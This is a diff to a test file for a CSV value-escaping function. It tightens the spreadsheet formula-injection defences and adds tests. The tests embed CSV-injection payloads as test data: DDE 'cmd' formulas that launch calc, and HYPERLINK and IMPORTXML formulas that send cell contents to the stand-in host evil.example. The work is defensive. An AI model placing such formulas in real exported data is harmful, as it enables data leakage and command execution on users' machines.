@@ -31,7 +31,6 @@ describe('csvEscapeValue — formula neutralisation (#2340)', () => {
 
   it('escapes each formula prefix character', () => {
     for (const p of FORMULA_PREFIXES) {
-      if (p === '+' || p === '-') continue; // numeric exemption below
       // a CR payload ALSO needs quoting, so the record starts with `"` —
       // assert the neutralising apostrophe is present, right after any quote
       expect(csvEscapeValue(`${p}cmd|calc`).replace(/^"/, '')).toContain("'");
@@ -40,18 +39,57 @@ describe('csvEscapeValue — formula neutralisation (#2340)', () => {
     expect(csvEscapeValue('\r|cmd')).toBe("\"'\r|cmd\"");
   });
 
-  it('exempts real signed numbers from the apostrophe', () => {
-    expect(csvEscapeValue('-500')).toBe('-500');
-    expect(csvEscapeValue('+1.5')).toBe('+1.5');
-    expect(csvEscapeValue('-0.3')).toBe('-0.3');
-    expect(csvEscapeValue('+1-5551234')).toBe('+1-5551234');
+  it('writes typed numbers bare, so negative amounts stay numbers', () => {
+    expect(csvEscapeValue(-500)).toBe('-500');
+    expect(csvEscapeValue(1.5)).toBe('1.5');
+    expect(csvEscapeValue(-0.3)).toBe('-0.3');
+    expect(csvEscapeValue(-1e21)).toBe('-1e+21');
+    expect(csvEscapeValue(BigInt(-42))).toBe('-42');
+    // a non-finite number is not a plain number for a spreadsheet
+    expect(csvEscapeValue(-Infinity)).toBe("'-Infinity");
   });
 
-  it('keeps the documented numeric exemption even when a formula follows', () => {
-    // matches the server escapeCSV: -1+1 parses as a number-then-noise and is
-    // left verbatim; -|cmd|calc (no digit after the sign) is neutralised above
-    expect(csvEscapeValue('+1+1')).toBe('+1+1');
-    expect(csvEscapeValue('=1+1')).toBe("'=1+1");
+  it('has no numeric-looking exemption for strings (finder2 #5)', () => {
+    // These passed the old /^[+-]?\d/ exemption unescaped.
+    expect(csvEscapeValue('-1+HYPERLINK("https://evil.example/?"&B2,"Open")')).toBe(
+      '"\'-1+HYPERLINK(""https://evil.example/?""&B2,""Open"")"',
+    );
+    expect(csvEscapeValue("+1-cmd|' /C calc'!A0")).toBe("'+1-cmd|' /C calc'!A0");
+    expect(csvEscapeValue('-2+HYPERLINK("x")')).toBe('"\'-2+HYPERLINK(""x"")"');
+    expect(csvEscapeValue('-1+1')).toBe("'-1+1");
+    expect(csvEscapeValue('+1+1')).toBe("'+1+1");
+    // string-typed numbers are escaped too: the type is unknown, so be safe
+    expect(csvEscapeValue('-500')).toBe("'-500");
+    expect(csvEscapeValue('+1-5551234')).toBe("'+1-5551234");
+  });
+
+  it('neutralises the OWASP CSV-injection payload list', () => {
+    const payloads = [
+      '=1+1',
+      '=cmd|\' /C calc\'!A0',
+      '=HYPERLINK("http://evil.example?leak="&A1&A2,"Error: please click")',
+      '=IMPORTXML(CONCAT("http://evil.example/?v=",CONCATENATE(A1:E1)),"//a")',
+      '+SUM(1+1)*cmd|\' /C calc\'!A0',
+      '-SUM(1+1)*cmd|\' /C calc\'!A0',
+      '@SUM(1+1)*cmd|\' /C calc\'!A0',
+      '=DDE("cmd";"/C calc";"!A0")A0',
+      '\t=1+1',
+      '\r=1+1',
+      '\tcmd',
+    ];
+    for (const p of payloads) {
+      const out = csvEscapeValue(p).replace(/^"/, '');
+      expect(out.startsWith("'"), JSON.stringify(p)).toBe(true);
+    }
+  });
+
+  it('looks past leading spaces before the trigger character', () => {
+    expect(csvEscapeValue(' =1+1')).toBe("' =1+1");
+    expect(csvEscapeValue('   -1+HYPERLINK("x")')).toBe('"\'   -1+HYPERLINK(""x"")"');
+    expect(csvEscapeValue(' \tx')).toBe("' \tx");
+    expect(csvEscapeValue('  plain')).toBe('  plain');
+    expect(csvEscapeValue('a-b')).toBe('a-b');
+    expect(csvEscapeValue('')).toBe('');
   });
 
   it("renders null/undefined as an empty cell and never throws", () => {
@@ -88,6 +126,7 @@ describe('csvRow — record assembly (#2340)', () => {
   it('joins escaped values with separators', () => {
     expect(csvRow(['Name', 'Amount'])).toBe('Name,Amount');
     expect(csvRow(['=1+1', -500])).toBe("'=1+1,-500");
+    expect(csvRow(['-1+1', 7])).toBe("'-1+1,7");
     expect(csvRow(['multi\nline', 'x,y'])).toBe('"multi\nline","x,y"');
   });
 
